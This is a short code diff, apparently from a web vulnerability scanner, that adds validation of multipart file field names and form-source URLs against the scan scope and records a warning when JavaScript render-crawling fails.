                 "headers": safe_headers,
             }
-            key = (method, validated_url.split("#", 1)[0], body)
+            file_fields = request.get("file_fields") or []
+            if file_fields:
+                if (content_type != "multipart" or not isinstance(file_fields, (list, tuple))
+                        or len(file_fields) > 16 or any(
+                            not isinstance(name, str) or not name or len(name) > 128
+                            or "\r" in name or "\n" in name for name in file_fields)):
+                    return None
+                cleaned["file_fields"] = list(file_fields)
+            source = request.get("form_source")
+            if isinstance(source, str) and len(source) <= 2048:
+                source_url = self._validate_url(source)
+                if source_url and (not scope or scope.is_in_scope(source_url)):
+                    cleaned["form_source"] = source_url
+            key = (method, validated_url.split("#", 1)[0], body, content_type, tuple(file_fields))
             return cleaned, key
 
         for request in list(pool) + list(extra_requests or []):
@@ -5861,6 +6046,15 @@ class ToolExecutor:
                  f"{len(findings)} finding(s), {len(discovered)} URL(s) discovered."]
         if rc_note:
             lines.append(f"[render-crawl] {rc_note}")
+            if any(word in rc_note.lower() for word in ("skipped", "failed", "error", "timeout")):
+                warning = "Coverage reduced: no successful JavaScript render-crawl; static HTTP crawling only."
+                lines.append(warning)
+                eng = getattr(self, "_engine_ref", None)
+                if eng is not None:
+                    warnings = getattr(eng, "_coverage_warnings", [])
+                    if warning not in warnings:
+                        warnings.append(warning)
+                    eng._coverage_warnings = warnings
         confirmed = [f for f in findings if f.get("verified")]
         if confirmed:
             lines.append(f"\n[!!!] CONFIRMED ({len(confirmed)}):")
